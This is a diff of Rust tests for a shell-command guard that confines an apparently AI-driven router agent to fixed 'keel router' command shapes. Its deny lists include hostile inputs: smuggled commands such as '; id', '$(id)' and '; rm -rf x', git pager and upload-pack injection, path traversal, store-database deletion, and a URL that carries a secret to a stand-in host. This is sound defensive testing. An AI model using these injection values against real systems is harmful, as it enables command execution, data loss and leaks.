@@ -29,36 +29,36 @@ fn router_bash_guard_judges_plain_words_so_shell_cannot_reassemble_a_denied_flag
         "gh pr view https://evil.example/o/SECRET/pull/1",
         "gh pr list --json number -q env",
         "gh pr view 1 --web",
-        "scripts/router-worker.sh spawn a ../x .router/briefs/a.md opus",
-        "scripts/router-worker.sh wait ../x",
-        "scripts/router-worker.sh wait n;id",
-        "scripts/router-worker.sh wait $(id)",
+        "keel router worker spawn a ../x .router/briefs/a.md opus",
+        "keel router worker wait ../x",
+        "keel router worker wait n;id",
+        "keel router worker wait $(id)",
         "rm -rf x",
         "claude -p hi",
         "kill 1",
         "git -c core.pager=sh log",
-        "scripts/router-watch.sh pushed 1a2b3c4 main --upload-pack=x",
-        "scripts/router-watch.sh commit -b x y",
-        "scripts/router-watch.sh commit b 1a2b3c4 ../x",
-        "X=1 scripts/router-watch.sh signed 1a2b3c4",
-        "scripts/router-watch.sh watch main",
-        "scripts/router-watch.sh signed",
-        "scripts/router-watch.sh signed $(id)",
+        "keel router watch pushed 1a2b3c4 main --upload-pack=x",
+        "keel router watch commit -b x y",
+        "keel router watch commit b 1a2b3c4 ../x",
+        "X=1 keel router watch signed 1a2b3c4",
+        "keel router watch watch main",
+        "keel router watch signed",
+        "keel router watch signed $(id)",
         // the watch word class: plain words only, never a dots-only path, a rev expression or a flag
-        "scripts/router-watch.sh merged 1a2b3c4 main+x",
-        "scripts/router-watch.sh commit a:b 1a2b3c4",
-        "scripts/router-watch.sh signed HEAD^",
-        "scripts/router-watch.sh signed HEAD~1",
-        "scripts/router-watch.sh merged 1a2b3c4 main@{1}",
-        r#"scripts/router-watch.sh signed "1a2b3c4""#,
-        "scripts/router-watch.sh signed '1a2b3c4'",
-        r"scripts/router-watch.sh signed 1a2b\3c4",
-        "scripts/router-watch.sh signed  1a2b3c4",
-        "scripts/router-watch.sh commit b 1a2b3c4 .",
-        "scripts/router-watch.sh commit b 1a2b3c4 ..",
-        "scripts/router-watch.sh commit b 1a2b3c4 ...",
-        "scripts/router-watch.sh pushed 1a2b3c4 a--output",
-        "scripts/router-watch.sh signed x=y",
+        "keel router watch merged 1a2b3c4 main+x",
+        "keel router watch commit a:b 1a2b3c4",
+        "keel router watch signed HEAD^",
+        "keel router watch signed HEAD~1",
+        "keel router watch merged 1a2b3c4 main@{1}",
+        r#"keel router watch signed "1a2b3c4""#,
+        "keel router watch signed '1a2b3c4'",
+        r"keel router watch signed 1a2b\3c4",
+        "keel router watch signed  1a2b3c4",
+        "keel router watch commit b 1a2b3c4 .",
+        "keel router watch commit b 1a2b3c4 ..",
+        "keel router watch commit b 1a2b3c4 ...",
+        "keel router watch pushed 1a2b3c4 a--output",
+        "keel router watch signed x=y",
     ] {
         assert!(bash(denied).is_some(), "guard allowed {denied:?}");
     }
@@ -66,9 +66,9 @@ fn router_bash_guard_judges_plain_words_so_shell_cannot_reassemble_a_denied_flag
     let t = Instant::now();
     assert!(bash(&format!("rm -rf x{}y", " ".repeat(100_000))).is_some());
     assert!(t.elapsed() < Duration::from_secs(3), "guard took {:?} on a long command", t.elapsed());
-    assert!(bash("rm x").unwrap().contains("scripts/router-watch.sh commit|signed|merged|pushed|tagged"), "deny message omits the watch shape");
-    assert!(bash("rm x").unwrap().contains("scripts/router-inbox.sh"), "deny message omits the inbox shape");
-    assert!(bash("rm x").unwrap().contains("scripts/router-app.sh"), "deny message omits the update log's shapes");
+    assert!(bash("rm x").unwrap().contains("keel router watch commit|signed|merged|pushed|tagged"), "deny message omits the watch shape");
+    assert!(bash("rm x").unwrap().contains("keel router inbox"), "deny message omits the inbox shape");
+    assert!(bash("rm x").unwrap().contains("keel router app"), "deny message omits the update log's shapes");
 
     let mut allowed = vec![
         "git log --oneline -5".to_string(),
@@ -78,15 +78,15 @@ fn router_bash_guard_judges_plain_words_so_shell_cannot_reassemble_a_denied_flag
         "gh pr view 12 --json title,state".into(),
         "gh pr list --state open -L 5 --author vuluu".into(),
         "gh pr status".into(),
-        "scripts/router-worker.sh spawn e-x-w1 /Users/o/Keel-x .router/briefs/e-x-w1.md opus".into(),
-        "scripts/router-worker.sh worktree add wu/E-X/w1-a".into(),
-        "scripts/router-worker.sh stop e-x-w1".into(),
-        "scripts/router-watch.sh commit wu/E-SEED2/w12-owner-watch fa5a25d16d953d5858c35b58e6025a6a7903ff8b skills/keel-router/SKILL.md .claude/skills/keel-router/SKILL.md".into(),
-        "scripts/router-watch.sh signed fa5a25d16d953d5858c35b58e6025a6a7903ff8b".into(),
-        "scripts/router-watch.sh merged fa5a25d epic/E-SEED2".into(),
-        "scripts/router-watch.sh pushed fa5a25d main".into(),
-        "scripts/router-watch.sh tagged v0.2.0 fa5a25d".into(),
-        "scripts/router-watch.sh commit b fa5a25d .claude/x .a.b/c".into(),
+        "keel router worker spawn e-x-w1 /Users/o/Keel-x .router/briefs/e-x-w1.md opus".into(),
+        "keel router worker worktree add wu/E-X/w1-a".into(),
+        "keel router worker stop e-x-w1".into(),
+        "keel router watch commit wu/E-SEED2/w12-owner-watch fa5a25d16d953d5858c35b58e6025a6a7903ff8b skills/keel-router/SKILL.md .claude/skills/keel-router/SKILL.md".into(),
+        "keel router watch signed fa5a25d16d953d5858c35b58e6025a6a7903ff8b".into(),
+        "keel router watch merged fa5a25d epic/E-SEED2".into(),
+        "keel router watch pushed fa5a25d main".into(),
+        "keel router watch tagged v0.2.0 fa5a25d".into(),
+        "keel router watch commit b fa5a25d .claude/x .a.b/c".into(),
     ];
     // permissions.allow serves workers and the router alike: every router entry is a shape the guard
     // accepts (one source of truth, no drift); every worker-only entry is one it refuses the router.
@@ -100,34 +100,34 @@ fn router_bash_guard_judges_plain_words_so_shell_cannot_reassemble_a_denied_flag
         let cmd = match a.strip_suffix(" *") {
             Some(p) if p.ends_with(" stop") || p.ends_with(" resume") || p.ends_with(" status") || p.ends_with(" watchdog start") => format!("{p} n"),
             Some(p) if p.ends_with(" worktree add") || p.ends_with(" worktree remove") => format!("{p} wu/E-X/w1-a"),
-            Some(p) if p.ends_with("router-watch.sh") => format!("{p} signed 1a2b3c4"),
+            Some(p) if p.ends_with("router watch") => format!("{p} signed 1a2b3c4"),
             // E-WSANDBOX.W7 G1: one line per kind
-            Some(p) if p.contains("router-watch.sh ") => format!("{p} 1a2b3c4"),
-            Some(p) if p.ends_with("router-inbox.sh watch") => format!("{p} 6600"),
-            Some(p) if p.ends_with("router-inbox.sh consume") => format!("{p} 1794659383-abc123"),
-            Some(p) if p.ends_with("router-app.sh start") => format!("{p} keel-1c"),
-            Some(p) if p.ends_with("router-app.sh stage") => format!("{p} E-APPLIST.W1 plan-to-read 1a2b3c4"),
-            Some(p) if p.ends_with("router-app.sh del") => format!("{p} question/q1"),
+            Some(p) if p.contains("router watch ") => format!("{p} 1a2b3c4"),
+            Some(p) if p.ends_with("router inbox watch") => format!("{p} 6600"),
+            Some(p) if p.ends_with("router inbox consume") => format!("{p} 1794659383-abc123"),
+            Some(p) if p.ends_with("router app start") => format!("{p} keel-1c"),
+            Some(p) if p.ends_with("router app stage") => format!("{p} E-APPLIST.W1 plan-to-read 1a2b3c4"),
+            Some(p) if p.ends_with("router app del") => format!("{p} question/q1"),
             // E-APPLIVE.W1: an item's draft published or taken down, the catching-up mark
-            Some(p) if p.ends_with("router-app.sh item put") || p.ends_with("router-app.sh item del") || p.ends_with("router-app.sh item note") => {
+            Some(p) if p.ends_with("router app item put") || p.ends_with("router app item del") || p.ends_with("router app item note") => {
                 format!("{p} a-1")
             }
             // E-APPHIST.W1: a worker tied to an item
-            Some(p) if p.ends_with("router-app.sh item worker") => format!("{p} a-1 w-1"),
+            Some(p) if p.ends_with("router app item worker") => format!("{p} a-1 w-1"),
             // E-ROUTERMERGE: merge, sync and push after the owner's sign-off
-            Some(p) if p.ends_with("router-worker.sh merge") => format!("{p} wu/E-X/w1-a 0123456789abcdef0123456789abcdef01234567"),
-            Some(p) if p.ends_with("router-worker.sh sync") => format!("{p} epic/E-X"),
-            Some(p) if p.ends_with("router-worker.sh push") => format!("{p} main"),
+            Some(p) if p.ends_with("router worker merge") => format!("{p} wu/E-X/w1-a 0123456789abcdef0123456789abcdef01234567"),
+            Some(p) if p.ends_with("router worker sync") => format!("{p} epic/E-X"),
+            Some(p) if p.ends_with("router worker push") => format!("{p} main"),
             // E-SANDTRIM.W2: a worker's refused command read, approved and revoked
-            Some(p) if p.ends_with("router-worker.sh request") || p.ends_with("router-worker.sh revoke") => format!("{p} n 1"),
-            Some(p) if p.ends_with("router-worker.sh approve") => {
+            Some(p) if p.ends_with("router worker request") || p.ends_with("router worker revoke") => format!("{p} n 1"),
+            Some(p) if p.ends_with("router worker approve") => {
                 format!("{p} n 1 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef --minutes 120")
             }
-            Some(p) if p.starts_with("scripts/") => format!("{p} n /w .router/briefs/n.md opus"),
+            Some(p) if p.starts_with("keel router ") => format!("{p} n /w .router/briefs/n.md opus"),
             Some(p) => format!("{p} HEAD"),
             None => a.to_string(),
         };
-        if ["cargo ", "keel "].iter().any(|w| a.starts_with(w)) {
+        if ["cargo ", "keel "].iter().any(|w| a.starts_with(w)) && !a.starts_with("keel router ") {
             worker_only.push(cmd);
         } else {
             allowed.push(cmd);
@@ -145,15 +145,11 @@ fn router_bash_guard_judges_plain_words_so_shell_cannot_reassemble_a_denied_flag
 /// body file it reads; a quoted body or any other notify path is not a shape the guard allows.
 #[test]
 fn router_guard_allows_the_owner_sender_only_as_a_plain_shape() {
-    for ok in ["scripts/notify-owner.py --check", "scripts/notify-owner.py --send", "scripts/notify-owner.py --dry-run"] {
+    for ok in ["keel router notify --check", "keel router notify --send", "keel router notify --dry-run"] {
         assert_eq!(bash(ok), None, "guard denied {ok:?}");
     }
-    for bad in [
-        "scripts/notify-owner.py --send hello",
-        "scripts/notify-owner.py --send 'hello; rm -rf x'",
-        "scripts/notify-owner.py --check extra",
-        "scripts/notify-owner.py",
-    ] {
+    for bad in ["keel router notify --send hello", "keel router notify --send 'hello; rm -rf x'", "keel router notify --check extra", "scripts/notify-owner.py"]
+    {
         assert!(bash(bad).is_some(), "guard allowed {bad:?}");
     }
     let write = |p: &str| guard("router", "Write", serde_json::json!({ "file_path": p }));
@@ -302,40 +298,40 @@ fn router_guard_allows_send_message_to_a_named_worker_as_the_harness_sends_it() 
 #[test]
 fn router_guard_admits_the_inbox_watcher_and_consume_but_never_post() {
     for ok in [
-        "scripts/router-inbox.sh init",
-        "scripts/router-inbox.sh status",
-        "scripts/router-inbox.sh watch 6600",
-        "scripts/router-inbox.sh watch 0",
-        "scripts/router-inbox.sh consume 1794659383-abc123",
-        "scripts/router-inbox.sh consume 1a.b_c-D",
+        "keel router inbox init",
+        "keel router inbox status",
+        "keel router inbox watch 6600",
+        "keel router inbox watch 0",
+        "keel router inbox consume 1794659383-abc123",
+        "keel router inbox consume 1a.b_c-D",
     ] {
         assert_eq!(bash(ok), None, "guard denied documented shape {ok:?}");
     }
     let settings = settings();
     let allow: Vec<&str> = settings["permissions"]["allow"].as_array().unwrap().iter().map(|v| v.as_str().unwrap()).collect();
-    assert!(!allow.contains(&"Bash(scripts/router-inbox.sh *)"), "settings still admit every inbox verb: {allow:?}");
+    assert!(!allow.contains(&"Bash(keel router inbox *)"), "settings still admit every inbox verb: {allow:?}");
     assert!(
-        allow.contains(&"Bash(scripts/router-inbox.sh watch *)") && allow.contains(&"Bash(scripts/router-inbox.sh consume *)"),
+        allow.contains(&"Bash(keel router inbox watch *)") && allow.contains(&"Bash(keel router inbox consume *)"),
         "the router's two shapes are not allowlisted: {allow:?}"
     );
     for denied in [
         "scripts/router-inbox.sh",
-        "scripts/router-inbox.sh post",
-        "scripts/router-inbox.sh post e-rguard-w3 REPORT hi",
-        "scripts/router-inbox.sh watch",
-        "scripts/router-inbox.sh watch -1",
-        "scripts/router-inbox.sh watch 1x",
-        "scripts/router-inbox.sh watch 6600 extra",
-        "scripts/router-inbox.sh consume",
-        "scripts/router-inbox.sh consume ../x",
-        "scripts/router-inbox.sh consume x/y",
-        "scripts/router-inbox.sh consume 1794659383-abc extra",
-        "scripts/router-inbox.sh init extra",
-        "scripts/router-inbox.sh status extra",
-        "scripts/router-inbox.sh rm x",
-        "scripts/router-inbox.sh watch 6600; id",
-        r#"scripts/router-inbox.sh watch "6600""#,
-        "X=1 scripts/router-inbox.sh watch 6600",
+        "keel router inbox post",
+        "keel router inbox post e-rguard-w3 REPORT hi",
+        "keel router inbox watch",
+        "keel router inbox watch -1",
+        "keel router inbox watch 1x",
+        "keel router inbox watch 6600 extra",
+        "keel router inbox consume",
+        "keel router inbox consume ../x",
+        "keel router inbox consume x/y",
+        "keel router inbox consume 1794659383-abc extra",
+        "keel router inbox init extra",
+        "keel router inbox status extra",
+        "keel router inbox rm x",
+        "keel router inbox watch 6600; id",
+        r#"keel router inbox watch "6600""#,
+        "X=1 keel router inbox watch 6600",
     ] {
         assert!(bash(denied).is_some(), "guard allowed {denied:?}");
     }
@@ -347,62 +343,62 @@ fn router_guard_admits_the_inbox_watcher_and_consume_but_never_post() {
 #[test]
 fn router_guard_admits_the_update_log_in_plain_words_only() {
     for ok in [
-        "scripts/router-app.sh start keel-1c",
-        "scripts/router-app.sh start a",
-        "scripts/router-app.sh stage E-APPLIST.W1 plan-in-work",
-        "scripts/router-app.sh stage E-APPLIST.W1 plan-to-read 1a2b3c4",
-        "scripts/router-app.sh stage E-X.W12 plan-approved",
-        "scripts/router-app.sh stage E-X.W1 building fa5a25d16d953d5858c35b58e6025a6a7903ff8b",
-        "scripts/router-app.sh stage E-X.W1 in-review",
-        "scripts/router-app.sh del question/q-1",
-        "scripts/router-app.sh del wu/E-X.W1/stage",
+        "keel router app start keel-1c",
+        "keel router app start a",
+        "keel router app stage E-APPLIST.W1 plan-in-work",
+        "keel router app stage E-APPLIST.W1 plan-to-read 1a2b3c4",
+        "keel router app stage E-X.W12 plan-approved",
+        "keel router app stage E-X.W1 building fa5a25d16d953d5858c35b58e6025a6a7903ff8b",
+        "keel router app stage E-X.W1 in-review",
+        "keel router app del question/q-1",
+        "keel router app del wu/E-X.W1/stage",
     ] {
         assert_eq!(bash(ok), None, "guard denied documented shape {ok:?}");
     }
     for denied in [
         "scripts/router-app.sh",
-        "scripts/router-app.sh start",
-        "scripts/router-app.sh start keel-1c extra",
-        "scripts/router-app.sh set worker/w1 1",
-        "scripts/router-app.sh set router keel-1c",
-        r#"scripts/router-app.sh set question/q1 "x""#,
-        r#"scripts/router-app.sh alert {"headline":"h"}"#,
-        "scripts/router-app.sh alert x",
-        "scripts/router-app.sh del router",
-        "scripts/router-app.sh del facts",
-        "scripts/router-app.sh del worker/w1",
-        "scripts/router-app.sh del worker/w1/report",
-        "scripts/router-app.sh del epic/E-X/paused",
-        "scripts/router-app.sh del wu/E-X.W1/conflict",
-        "scripts/router-app.sh del question/q1 extra",
-        "scripts/router-app.sh stage E-X.W1",
-        "scripts/router-app.sh stage E-X.W1 done",
-        "scripts/router-app.sh stage E-X.W1 building 1a2b3c4 extra",
-        "scripts/router-app.sh stage E-X.W1 building HEAD",
-        "scripts/router-app.sh stage E-X.W1 building HEAD~1",
-        "scripts/router-app.sh start 'keel-1c'",
-        r#"scripts/router-app.sh start "keel-1c""#,
-        "scripts/router-app.sh start $USER",
-        "scripts/router-app.sh start keel-1c > x",
-        "scripts/router-app.sh start keel-1c; id",
-        "scripts/router-app.sh start keel-1c && id",
-        "X=1 scripts/router-app.sh start keel-1c",
-        "scripts/../scripts/router-app.sh start keel-1c",
-        "scripts/router-app.sh del question/../x",
-        "scripts/router-app.sh wipe",
-        "sh scripts/router-app.sh start keel-1c",
-        "./scripts/router-app.sh start keel-1c",
+        "keel router app start",
+        "keel router app start keel-1c extra",
+        "keel router app set worker/w1 1",
+        "keel router app set router keel-1c",
+        r#"keel router app set question/q1 "x""#,
+        r#"keel router app alert {"headline":"h"}"#,
+        "keel router app alert x",
+        "keel router app del router",
+        "keel router app del facts",
+        "keel router app del worker/w1",
+        "keel router app del worker/w1/report",
+        "keel router app del epic/E-X/paused",
+        "keel router app del wu/E-X.W1/conflict",
+        "keel router app del question/q1 extra",
+        "keel router app stage E-X.W1",
+        "keel router app stage E-X.W1 done",
+        "keel router app stage E-X.W1 building 1a2b3c4 extra",
+        "keel router app stage E-X.W1 building HEAD",
+        "keel router app stage E-X.W1 building HEAD~1",
+        "keel router app start 'keel-1c'",
+        r#"keel router app start "keel-1c""#,
+        "keel router app start $USER",
+        "keel router app start keel-1c > x",
+        "keel router app start keel-1c; id",
+        "keel router app start keel-1c && id",
+        "X=1 keel router app start keel-1c",
+        "scripts/../keel router app start keel-1c",
+        "keel router app del question/../x",
+        "keel router app wipe",
+        "sh keel router app start keel-1c",
+        "./keel router app start keel-1c",
     ] {
         assert!(bash(denied).is_some(), "guard allowed {denied:?}");
     }
     assert!(
-        bash("scripts/router-app.sh set worker/w1 1")
+        bash("keel router app set worker/w1 1")
             .unwrap()
-            .contains("router-app.sh start <name>|stage <wu> <stage> [<tip>]|del question/<id>|del wu/<wu>/stage"),
+            .contains("keel router app start <name>|stage <wu> <stage> [<tip>]|del question/<id>|del wu/<wu>/stage"),
         "the deny message does not name the update log's shapes"
     );
     assert!(
-        bash("scripts/router-app.sh item get a")
+        bash("keel router app item get a")
             .unwrap()
             .contains("|item put|del|note <code>|item worker <code> <worker-name>|show items|sync begin|end|inbox wait (the store's script; item note reads the draft .router/app/notes/<code>.json, show items reads the items, inbox wait is the watch on the owner's inbox outside app mode)"),
         "the deny message does not name the item, note, worker, show, sync and inbox shapes"
@@ -436,74 +432,74 @@ fn the_guards_draft_path_is_the_folder_the_script_reads_from_the_main_checkout()
 #[test]
 fn router_guard_admits_item_drafts_and_the_item_and_sync_words_only() {
     for ok in [
-        "scripts/router-app.sh item put a",
-        "scripts/router-app.sh item put e-applive-w1-plan",
-        "scripts/router-app.sh item del q-1",
-        "scripts/router-app.sh sync begin",
-        "scripts/router-app.sh sync end",
-        "scripts/router-app.sh item note a",
-        "scripts/router-app.sh item note e-apphist-w1",
-        &format!("scripts/router-app.sh item note {}", "a".repeat(41)),
-        "scripts/router-app.sh item worker a w1",
-        "scripts/router-app.sh item worker e-apphist-w1 e-apphist-w1-build",
-        &format!("scripts/router-app.sh item worker {} {}", "a".repeat(41), "b".repeat(41)),
-        "scripts/router-app.sh show items",
+        "keel router app item put a",
+        "keel router app item put e-applive-w1-plan",
+        "keel router app item del q-1",
+        "keel router app sync begin",
+        "keel router app sync end",
+        "keel router app item note a",
+        "keel router app item note e-apphist-w1",
+        &format!("keel router app item note {}", "a".repeat(41)),
+        "keel router app item worker a w1",
+        "keel router app item worker e-apphist-w1 e-apphist-w1-build",
+        &format!("keel router app item worker {} {}", "a".repeat(41), "b".repeat(41)),
+        "keel router app show items",
     ] {
         assert_eq!(bash(ok), None, "guard denied {ok:?}");
     }
     for denied in [
-        "scripts/router-app.sh item",
-        "scripts/router-app.sh item put",
-        "scripts/router-app.sh item put a b",
-        "scripts/router-app.sh item get a",
-        "scripts/router-app.sh item put A",
-        "scripts/router-app.sh item put -a",
-        "scripts/router-app.sh item put a.json",
-        "scripts/router-app.sh item put ../a",
-        "scripts/router-app.sh item put 'a'",
-        "scripts/router-app.sh item put a; id",
-        "scripts/router-app.sh item put a > x",
-        "scripts/router-app.sh item put $X",
-        "scripts/router-app.sh sync",
-        "scripts/router-app.sh sync start",
-        "scripts/router-app.sh sync end now",
-        "scripts/router-app.sh sync END",
-        &format!("scripts/router-app.sh item put {}", "a".repeat(42)),
+        "keel router app item",
+        "keel router app item put",
+        "keel router app item put a b",
+        "keel router app item get a",
+        "keel router app item put A",
+        "keel router app item put -a",
+        "keel router app item put a.json",
+        "keel router app item put ../a",
+        "keel router app item put 'a'",
+        "keel router app item put a; id",
+        "keel router app item put a > x",
+        "keel router app item put $X",
+        "keel router app sync",
+        "keel router app sync start",
+        "keel router app sync end now",
+        "keel router app sync END",
+        &format!("keel router app item put {}", "a".repeat(42)),
         // item note: a code, nothing else; the text is a draft's, never an argument
-        "scripts/router-app.sh item note",
-        "scripts/router-app.sh item note a b",
-        "scripts/router-app.sh item note A",
-        "scripts/router-app.sh item note -a",
-        "scripts/router-app.sh item note a.json",
-        "scripts/router-app.sh item note ../a",
-        "scripts/router-app.sh item note a; id",
-        "scripts/router-app.sh item note a > x",
-        "scripts/router-app.sh item note $X",
-        &format!("scripts/router-app.sh item note {}", "a".repeat(42)),
+        "keel router app item note",
+        "keel router app item note a b",
+        "keel router app item note A",
+        "keel router app item note -a",
+        "keel router app item note a.json",
+        "keel router app item note ../a",
+        "keel router app item note a; id",
+        "keel router app item note a > x",
+        "keel router app item note $X",
+        &format!("keel router app item note {}", "a".repeat(42)),
         // item worker: a code and a worker name, in plain words
-        "scripts/router-app.sh item worker",
-        "scripts/router-app.sh item worker a",
-        "scripts/router-app.sh item worker a b c",
-        "scripts/router-app.sh item worker A b",
-        "scripts/router-app.sh item worker a B",
-        "scripts/router-app.sh item worker a -b",
-        "scripts/router-app.sh item worker a b; id",
-        "scripts/router-app.sh item worker a $X",
-        "scripts/router-app.sh item worker a ../b",
-        &format!("scripts/router-app.sh item worker {} b", "a".repeat(42)),
-        &format!("scripts/router-app.sh item worker a {}", "b".repeat(42)),
+        "keel router app item worker",
+        "keel router app item worker a",
+        "keel router app item worker a b c",
+        "keel router app item worker A b",
+        "keel router app item worker a B",
+        "keel router app item worker a -b",
+        "keel router app item worker a b; id",
+        "keel router app item worker a $X",
+        "keel router app item worker a ../b",
+        &format!("keel router app item worker {} b", "a".repeat(42)),
+        &format!("keel router app item worker a {}", "b".repeat(42)),
         // show items: bare
-        "scripts/router-app.sh show",
-        "scripts/router-app.sh show item",
-        "scripts/router-app.sh show items extra",
-        "scripts/router-app.sh show items > x",
-        "scripts/router-app.sh show items; id",
-        "scripts/router-app.sh show Items",
+        "keel router app show",
+        "keel router app show item",
+        "keel router app show items extra",
+        "keel router app show items > x",
+        "keel router app show items; id",
+        "keel router app show Items",
         // note <code> <by> <text> carries free text: only the watchdog's fixed argv runs it
-        "scripts/router-app.sh note e-x watchdog text",
-        "scripts/router-app.sh note e-x watchdog",
-        "scripts/router-app.sh note e-x worker:w1 text",
-        "scripts/router-app.sh note",
+        "keel router app note e-x watchdog text",
+        "keel router app note e-x watchdog",
+        "keel router app note e-x worker:w1 text",
+        "keel router app note",
     ] {
         assert!(bash(denied).is_some(), "guard allowed {denied:?}");
     }
@@ -596,9 +592,9 @@ fn sqlite3_is_outside_the_whitelist_in_any_shape_and_the_store_is_never_written(
         "scripts/sqlite3 x",
         "/usr/bin/sqlite3 .router/app/store.db",
         "env sqlite3 .router/app/store.db",
-        "scripts/router-app.sh sqlite3",
-        "scripts/router-app.sh sqlite3 .router/app/store.db",
-        "scripts/router-app.sh show items | sqlite3 x",
+        "keel router app sqlite3",
+        "keel router app sqlite3 .router/app/store.db",
+        "keel router app show items | sqlite3 x",
         "git status; sqlite3 x",
         "cat .router/app/store.db",
         "rm .router/app/store.db",
@@ -626,7 +622,7 @@ fn the_guard_and_the_app_script_take_the_same_words() {
     let path = common::path_with(d.path().join("shim"));
     assert!(common::cmd("git").args(["init", "-q"]).current_dir(&main).output().unwrap().status.success());
     let script = |words: &str| {
-        let o = common::cmd("sh").arg(main.join("scripts/router-app.sh")).args(words.split(' ')).env("PATH", &path).output().unwrap();
+        let o = common::cmd("sh").arg(main.join("scripts/router-app.sh")).args(words.split(' ')).current_dir(&main).env("PATH", &path).output().unwrap();
         let out = format!("{}{}", String::from_utf8_lossy(&o.stdout), String::from_utf8_lossy(&o.stderr));
         match o.status.code() {
             Some(0) => true,
@@ -705,7 +701,7 @@ fn the_guard_and_the_app_script_take_the_same_words() {
         probes.push(words.to_string());
     }
     for p in &probes {
-        let by_guard = bash(&format!("scripts/router-app.sh {p}")).is_none();
+        let by_guard = bash(&format!("keel router app {p}")).is_none();
         let by_script = script(p);
         assert_eq!(by_guard, by_script, "{p:?}: guard admits {by_guard}, script takes {by_script}");
     }
@@ -719,7 +715,7 @@ fn settings_allow_exactly_the_app_shapes_the_guard_admits() {
         .as_array()
         .unwrap()
         .iter()
-        .filter_map(|a| a.as_str().unwrap().strip_prefix("Bash(scripts/router-app.sh").map(String::from))
+        .filter_map(|a| a.as_str().unwrap().strip_prefix("Bash(keel router app").map(String::from))
         .collect();
     verbs.sort();
     assert_eq!(
@@ -751,11 +747,11 @@ fn settings_allow_exactly_the_app_shapes_the_guard_admits() {
         ("sync", "end"),
         ("inbox", "wait"),
     ] {
-        assert_eq!(bash(&format!("scripts/router-app.sh {v} {arg}")), None, "the guard refuses the allowed {v}");
+        assert_eq!(bash(&format!("keel router app {v} {arg}")), None, "the guard refuses the allowed {v}");
     }
-    assert_eq!(bash("scripts/router-app.sh show items"), None, "the guard refuses the allowed show items");
+    assert_eq!(bash("keel router app show items"), None, "the guard refuses the allowed show items");
     for v in ["set worker/w1 1", "alert x", "note e-x watchdog text"] {
-        assert!(bash(&format!("scripts/router-app.sh {v}")).is_some(), "the guard admits {v}");
+        assert!(bash(&format!("keel router app {v}")).is_some(), "the guard admits {v}");
     }
 }
 
@@ -768,7 +764,7 @@ fn the_guard_and_the_inbox_script_take_the_same_ids_and_seconds() {
     let inbox = d.path().join("inbox");
     std::fs::create_dir_all(inbox.join("read")).unwrap();
     let script = |args: &[&str], dir: &Path| {
-        let o = common::cmd("sh").arg(root().join("scripts/router-inbox.sh")).args(args).env("ROUTER_INBOX_DIR", dir).output().unwrap();
+        let o = common::cmd("sh").arg(root().join("scripts/router-inbox.sh")).args(args).current_dir(d.path()).env("ROUTER_INBOX_DIR", dir).output().unwrap();
         String::from_utf8_lossy(&o.stderr).into_owned()
     };
     let long = "a".repeat(300);
@@ -776,7 +772,7 @@ fn the_guard_and_the_inbox_script_take_the_same_ids_and_seconds() {
         let err = script(&["consume", id], &inbox);
         let by_script = err.contains("MISSING");
         assert!(by_script || err.contains("bad id"), "consume {id:?}: {err}");
-        let by_guard = bash(&format!("scripts/router-inbox.sh consume {id}")).is_none();
+        let by_guard = bash(&format!("keel router inbox consume {id}")).is_none();
         assert_eq!(by_guard, by_script, "consume {id:?}: guard admits {by_guard}, script takes {by_script} ({err})");
     }
     let none = d.path().join("no-inbox");
@@ -784,7 +780,7 @@ fn the_guard_and_the_inbox_script_take_the_same_ids_and_seconds() {
         let err = script(&["watch", n], &none);
         let by_script = err.contains("NO-INBOX");
         assert!(by_script || err.contains("max must be"), "watch {n:?}: {err}");
-        let by_guard = bash(&format!("scripts/router-inbox.sh watch {n}")).is_none();
+        let by_guard = bash(&format!("keel router inbox watch {n}")).is_none();
         assert_eq!(by_guard, by_script, "watch {n:?}: guard admits {by_guard}, script takes {by_script} ({err})");
     }
 }
@@ -969,23 +965,23 @@ fn keels_router_security_files_are_rule_bearing() {
 #[test]
 fn router_guard_admits_spawn_and_stop_and_refuses_wait_send_and_a_resume_with_arguments() {
     for ok in [
-        "scripts/router-worker.sh spawn w1 /Users/o/Keel-x .router/briefs/w1.md opus",
-        "scripts/router-worker.sh spawn w1 /Users/o/Keel-x .router/briefs/w1.md opus --review",
-        "scripts/router-worker.sh stop w1",
+        "keel router worker spawn w1 /Users/o/Keel-x .router/briefs/w1.md opus",
+        "keel router worker spawn w1 /Users/o/Keel-x .router/briefs/w1.md opus --review",
+        "keel router worker stop w1",
     ] {
         assert_eq!(bash(ok), None, "guard denied {ok:?}");
     }
     for no in [
-        "scripts/router-worker.sh resume w1 0b8a4f4e-1c2d-4e5f-8a9b-0c1d2e3f4a5b /Users/o/Keel-x .router/briefs/w1-r2.md",
-        "scripts/router-worker.sh wait w1",
-        "scripts/router-worker.sh send w1 .router/briefs/w1-r2.md",
-        "scripts/router-worker.sh brief w1 .router/briefs/w1-r2.md",
-        "scripts/router-worker.sh kill w1",
-        "scripts/router-worker.sh stopx w1",
-        "scripts/router-worker.sh stop \"w1\"",
-        "scripts/router-worker.sh stop $HOME",
-        "scripts/router-worker.sh stop ../w1",
-        "scripts/router-worker.sh stop w1; kill 1",
+        "keel router worker resume w1 0b8a4f4e-1c2d-4e5f-8a9b-0c1d2e3f4a5b /Users/o/Keel-x .router/briefs/w1-r2.md",
+        "keel router worker wait w1",
+        "keel router worker send w1 .router/briefs/w1-r2.md",
+        "keel router worker brief w1 .router/briefs/w1-r2.md",
+        "keel router worker kill w1",
+        "keel router worker stopx w1",
+        "keel router worker stop \"w1\"",
+        "keel router worker stop $HOME",
+        "keel router worker stop ../w1",
+        "keel router worker stop w1; kill 1",
     ] {
         assert!(bash(no).is_some(), "guard allowed {no:?}");
     }
@@ -1010,7 +1006,7 @@ fn settings_allow_exactly_the_launcher_shapes_the_guard_admits() {
         .as_array()
         .unwrap()
         .iter()
-        .filter_map(|a| a.as_str().unwrap().strip_prefix("Bash(scripts/router-worker.sh ").map(|m| m.trim_end_matches(" *)").trim_end_matches(')').to_string()))
+        .filter_map(|a| a.as_str().unwrap().strip_prefix("Bash(keel router worker ").map(|m| m.trim_end_matches(" *)").trim_end_matches(')').to_string()))
         .collect();
     // E-WSANDBOX.W7 C10: prune, bare
     assert_eq!(
@@ -1034,8 +1030,8 @@ fn settings_allow_exactly_the_launcher_shapes_the_guard_admits() {
             "worktree remove"
         ]
     );
-    assert_eq!(bash("scripts/router-worker.sh prune"), None, "the guard refuses the allowed prune");
-    assert_eq!(bash("scripts/router-worker.sh status"), None, "the guard refuses the allowed bare status");
+    assert_eq!(bash("keel router worker prune"), None, "the guard refuses the allowed prune");
+    assert_eq!(bash("keel router worker status"), None, "the guard refuses the allowed bare status");
     for (m, arg) in [
         ("resume", "w1"),
         ("status", "w1"),
